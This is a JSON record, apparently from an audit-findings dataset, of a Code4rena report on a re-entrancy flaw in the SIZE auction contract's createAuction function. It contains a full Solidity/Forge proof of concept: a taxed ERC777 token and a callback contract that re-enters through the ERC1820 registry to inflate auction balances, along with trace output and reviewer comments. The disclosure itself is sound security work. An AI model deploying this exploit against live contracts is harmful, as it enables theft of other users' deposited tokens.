@@ -1,0 +1,87 @@
+{
+  "assignment": {
+    "category": "token_integration",
+    "modes": [
+      "direct"
+    ],
+    "rule_ids": [
+      "token_integration.erc777_callback"
+    ],
+    "subcategory": "erc777_callback"
+  },
+  "finding": {
+    "auditfirm_id": "2",
+    "auditfirms_auditfirm": {
+      "logo_square": "code4rena_square.png",
+      "name": "Code4rena"
+    },
+    "bookmarked": false,
+    "content": "\nThe createAuction function lacks the check of re-entrancy. An attacker can use an ERC777 token with tax as the base token to create auctions. By registering ERC777TokensSender interface implementer in the ERC1820Registry contract, the attacker can re-enter the createAuction function and create more than one auction with less token. And the sum of the totalBaseAmount of these auctions will be greater than the token amount received by the SizeSealed contract. Finally, the attacker can take more money from the contract global pool which means stealing tokens from the other auctions and treasury.\n\n### Proof of Concept\n\nForge test\n\n    // SPDX-License-Identifier: GPL-3.0\n    pragma solidity 0.8.17;\n\n    import {Test} from \"forge-std/Test.sol\";\n\n    import {SizeSealedTest} from \"./SizeSealed.t.sol\";\n    import {ERC777} from \"openzeppelin-contracts/contracts/token/ERC777/ERC777.sol\";\n    import \"openzeppelin-contracts/contracts/utils/introspection/IERC1820Registry.sol\";\n    import {MockSeller} from \"./mocks/MockSeller.sol\";\n    import {MockERC20} from \"./mocks/MockERC20.sol\";\n\n    contract TaxERC777 is ERC777{\n        uint32 tax = 50; // 50% tax rate\n\n        constructor(string memory name_,\n            string memory symbol_,\n            address[] memory defaultOperators_) ERC777(name_, symbol_, defaultOperators_){}\n        \n        function mint(address rec, uint256 amount) external{\n            super._mint(rec, amount, \"\", \"\", false);\n        }\n\n        function _beforeTokenTransfer(\n            address operator,\n            address from,\n            address to,\n            uint256 amount\n        ) internal override {\n            if(to == address(0)||from==address(0)){ return;}\n            // tax just burn for test\n            \n        }\n\n        function _send(\n            address from,\n            address to,\n            uint256 amount,\n            bytes memory userData,\n            bytes memory operatorData,\n            bool requireReceptionAck\n        ) internal override {\n            uint tax_amount = amount* tax / 100;\n            _burn(from, tax_amount, \"\", \"\");\n            super._send(from, to, amount-tax_amount, userData, operatorData, requireReceptionAck);\n        }\n\n    }\n\n    contract Callback {\n        MockSeller seller;\n        uint128 baseToSell;\n\n        uint256 reserveQuotePerBase = 0.5e6 * uint256(type(uint128).max) / 1e18;\n        uint128 minimumBidQuote = 1e6;\n        // Auction parameters (cliff unlock)\n        uint32 startTime;\n        uint32 endTime;\n        uint32 unlockTime;\n        uint32 unlockEnd;\n        uint128 cliffPercent;\n\n        uint8 entry = 0;\n        uint128 amount_cut_tax;\n        constructor(MockSeller _seller, uint128 _baseToSell, uint256 _reserveQuotePerBase, uint128 _minimumBidQuote, uint32 _startTime, uint32 _endTime, uint32 _unlockTime, uint32 _unlockEnd, uint128 _cliffPercent){\n            seller = _seller;\n            baseToSell = _baseToSell;\n            reserveQuotePerBase = _reserveQuotePerBase;\n            minimumBidQuote = _minimumBidQuote;\n            startTime = _startTime;\n            endTime = _endTime;\n            unlockTime = _unlockTime;\n            unlockEnd = _unlockEnd;\n            cliffPercent = _cliffPercent;\n        }\n        function tokensToSend(address operator, address from, address to, uint256 amount, bytes calldata userData, bytes calldata operatorData) external{\n            if(from==address(0) || to==address(0)){return;}\n            if(entry == 0){\n                entry += 1;\n                amount_cut_tax = baseToSell / 2;\n                seller.createAuction(\n                    amount_cut_tax, reserveQuotePerBase, minimumBidQuote, startTime, endTime, unlockTime, unlockEnd, cliffPercent\n                );\n                return;\n            }\n            else if(entry == 1){\n                entry += 1;\n                ERC777(msg.sender).transferFrom(from, to, amount_cut_tax);\n                return;\n            }\n            entry += 1;\n            return;\n            \n        }\n        function canImplementInterfaceForAddress(bytes32 interfaceHash, address addr) external view returns(bytes32){return keccak256(abi.encodePacked(\"ERC1820_ACCEPT_MAGIC\"));}\n    }\n\n    contract MyTest is SizeSealedTest {\n        \n        IERC1820Registry internal constant _ERC1820_REGISTRY = IERC1820Registry(0x1820a4B7618BdE71Dce8cdc73aAB6C95905faD24);\n        function testCreateAuctionFromErc777() public {\n            TaxERC777 tax777Token;\n            address[] memory addrme = new address[](1);\n            addrme[0] = address(this);\n            tax777Token = new TaxERC777(\"t7\", \"t7\", addrme);\n            \n            seller = new MockSeller(address(auction), quoteToken, MockERC20(address(tax777Token)));\n            Callback callbackImpl = new Callback(seller, baseToSell, reserveQuotePerBase, minimumBidQuote, startTime, endTime, unlockTime, unlockEnd, cliffPercent);\n\n            // just without adding more function to MockSeller\n            vm.startPrank(address(seller));\n            _ERC1820_REGISTRY.setInterfaceImplementer(address(seller), keccak256(\"ERC777TokensSender\"), address(callbackImpl));\n            tax777Token.approve(address(callbackImpl), type(uint256).max);\n            vm.stopPrank();\n            seller.createAuction(\n                baseToSell, reserveQuotePerBase, minimumBidQuote, startTime, endTime, unlockTime, unlockEnd, cliffPercent\n            );\n            uint auction_balance = tax777Token.balanceOf(address(auction));\n            uint128 auction1_amount = get_auction_base_amount(1);\n            uint128 auction2_amount = get_auction_base_amount(2);\n            emit log_named_uint(\"auction balance\", auction_balance);\n            emit log_named_uint(\"auction 1 totalBaseAmount\", auction1_amount);\n            emit log_named_uint(\"auction 2 totalBaseAmount\", auction2_amount);\n            assertGt(auction1_amount+auction2_amount, auction_balance);\n        }\n\n        function get_auction_base_amount(uint id) private returns (uint128){\n            (, ,AuctionParameters memory para) = auction.idToAuction(id);\n            return para.totalBaseAmount;\n        }\n    }\n\nYou should fork mainnet because the test needs to call the ERC1820Registry contract at `0x1820a4B7618BdE71Dce8cdc73aAB6C95905faD24`\n\n    forge test --match-test testCreateAuctionFromErc777 -vvvvv --fork-url XXXXXXXX\n\nTest passed and print logs:\n\n    ...\n    ...\n        \u00e2\u201d\u0153\u00e2\u201d\u20ac [4900] SizeSealed::idToAuction(1) [staticcall]\n        \u00e2\u201d\u201a   \u00e2\u201d\u201d\u00e2\u201d\u20ac \u00e2\u2020\u0090 (1657269193, 1657269253, 1657269293, 1657270193, 0), (0xbfFb01bB2DDb4EfA87cB78EeCB8115AFAe6d2032, 0, 340282366920938463463374607431768211455, 0), (0x3A1148FE01e3c4721D93fe8A36c2b5C29109B6ae, 0xCe71065D4017F316EC606Fe4422e11eB2c47c246, 170141183460469231731687303, 10000000000000000000, 1000000, 0x0000000000000000000000000000000000000000000000000000000000000000, (9128267825790407824510503980134927506541852140766882823704734293547670668960, 16146712025506556794526643103432719420453319699545331060391615514163464043902))\n        \u00e2\u201d\u0153\u00e2\u201d\u20ac [4900] SizeSealed::idToAuction(2) [staticcall]\n        \u00e2\u201d\u201a   \u00e2\u201d\u201d\u00e2\u201d\u20ac \u00e2\u2020\u0090 (1657269193, 1657269253, 1657269293, 1657270193, 0), (0xbfFb01bB2DDb4EfA87cB78EeCB8115AFAe6d2032, 0, 340282366920938463463374607431768211455, 0), (0x3A1148FE01e3c4721D93fe8A36c2b5C29109B6ae, 0xCe71065D4017F316EC606Fe4422e11eB2c47c246, 170141183460469231731687303, 5000000000000000000, 1000000, 0x0000000000000000000000000000000000000000000000000000000000000000, (9128267825790407824510503980134927506541852140766882823704734293547670668960, 16146712025506556794526643103432719420453319699545331060391615514163464043902))\n        \u00e2\u201d\u0153\u00e2\u201d\u20ac emit log_named_uint(key: auction balance, val: 10000000000000000000)\n        \u00e2\u201d\u0153\u00e2\u201d\u20ac emit log_named_uint(key: auction 1 totalBaseAmount, val: 10000000000000000000)\n        \u00e2\u201d\u0153\u00e2\u201d\u20ac emit log_named_uint(key: auction 2 totalBaseAmount, val: 5000000000000000000)\n        \u00e2\u201d\u201d\u00e2\u201d\u20ac \u00e2\u2020\u0090 ()\n\n    Test result: ok. 1 passed; 0 failed; finished in 7.64s\n\n### Tools Used\n\nfoundry\n\n### Recommended Mitigation Steps\n\ncheck re-entrancy\n\n**[Trust (warden) commented](https://github.com/code-423n4/2022-11-size-findings/issues/192#issuecomment-1308007344):**\n > Very clever, but requires such ERC777 token to exist, interoperate with ERC1820 registry and be deposited by other sellers. Does such token exist?\n\n**[RagePit (SIZE) confirmed](https://github.com/code-423n4/2022-11-size-findings/issues/192#issuecomment-1322409870)**\n\n**[ronnyx2017 (warden) commented](https://github.com/code-423n4/2022-11-size-findings/issues/192#issuecomment-1332282361):**\n > > Very clever, but requires such ERC777 token to exist, interoperate with ERC1820 registry and be deposited by other sellers. Does such token exist?\n> \n> Hi, thanks, just for explaining in more detail about the exploit. As it says in https://eips.ethereum.org/EIPS/eip-777, \"The token contract MUST register the ERC777Token interface with its own address via [ERC-1820](https://eips.ethereum.org/EIPS/eip-1820).\". The interface of interoperating with ERC1820 registry is built into ERC777 by default. And what the attacker need to do is registering in the ERC1820 registry for his sender/receriver address.\n\n***\n\n",
+    "contest_id": "180",
+    "contest_link": "https://code4rena.com/contests/2022-11-size-contest",
+    "contest_prize_txt": "$42,500 USDC",
+    "finders_count": 1,
+    "firm_logo_square": "code4rena_square.png",
+    "firm_name": "Code4rena",
+    "general_score": 5,
+    "github_link": "https://github.com/code-423n4/2022-11-size-findings/issues/192",
+    "id": "5825",
+    "impact": "MEDIUM",
+    "issues_issue_finders": [
+      {
+        "wardens_warden": {
+          "handle": "ronnyx2017"
+        }
+      }
+    ],
+    "issues_issuetagscore": [
+      {
+        "tags_tag": {
+          "title": "Reentrancy"
+        }
+      },
+      {
+        "tags_tag": {
+          "title": "ERC777"
+        }
+      }
+    ],
+    "kind": "GIT",
+    "pdf_link": "",
+    "pdf_page_from": 0,
+    "protocol_id": "116",
+    "protocol_name": "SIZE",
+    "protocols_protocol": {
+      "name": "SIZE",
+      "protocols_protocolcategoryscore": [
+        {
+          "protocols_protocolcategory": {
+            "title": "Services"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "Yield Aggregator"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "Staking Pool"
+          },
+          "score": 0.5
+        }
+      ]
+    },
+    "quality_score": 5,
+    "read": false,
+    "report_date": {},
+    "slug": "m-04-auction-created-by-erc777-tokens-with-tax-can-be-stolen-by-re-entrancy-attack-code4rena-size-size-contest-git",
+    "source_link": "https://code4rena.com/reports/2022-11-size",
+    "sponsor_link": "https://twitter.com/sizemarkets",
+    "sponsor_name": "SIZE",
+    "summary": "\nThis bug report is about a vulnerability in the createAuction function of the SizeSealed contract. The vulnerability allows an attacker to use an ERC777 token with tax as the base token to create auctions. By registering ERC777TokensSender interface implementer in the ERC1820Registry contract, the attacker can re-enter the createAuction function and create more than one auction with less token. The sum of the totalBaseAmount of these auctions will be greater than the token amount received by the SizeSealed contract, allowing the attacker to take more money from the contract global pool.\n\nTo test this vulnerability, the foundry tool was used. The test passed and the result was ok, with 1 passed and 0 failed.\n\nTo mitigate this vulnerability, it is recommended to check for re-entrancy. This can be done by implementing a re-entrancy guard in the createAuction function.",
+    "title": "[M-04] Auction created by ERC777 Tokens with tax can be stolen by re-entrancy attack"
+  }
+}
